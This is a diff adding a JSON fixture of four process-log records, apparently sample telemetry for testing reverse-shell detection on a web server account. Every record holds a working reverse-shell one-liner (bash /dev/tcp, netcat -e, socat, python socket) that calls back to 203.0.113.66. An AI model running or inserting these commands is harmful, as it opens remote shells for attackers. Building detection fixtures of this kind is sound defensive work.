@@ -1,0 +1,30 @@
+[
+  {
+    "timestamp": "2026-12-22T09:00:00Z",
+    "Image": "/usr/bin/bash",
+    "CommandLine": "bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'",
+    "User": "www-data",
+    "ParentImage": "/usr/bin/bash"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:05Z",
+    "Image": "/usr/bin/nc.traditional",
+    "CommandLine": "nc 203.0.113.66 4444 -e /bin/bash",
+    "User": "www-data",
+    "ParentImage": "/usr/bin/bash"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:10Z",
+    "Image": "/usr/bin/socat",
+    "CommandLine": "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:203.0.113.66:9001",
+    "User": "www-data",
+    "ParentImage": "/usr/bin/bash"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:15Z",
+    "Image": "/usr/bin/python3",
+    "CommandLine": "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"203.0.113.66\",4242));os.dup2(s.fileno(),0);subprocess.call([\"/bin/sh\",\"-i\"])'",
+    "User": "www-data",
+    "ParentImage": "/usr/bin/bash"
+  }
+]
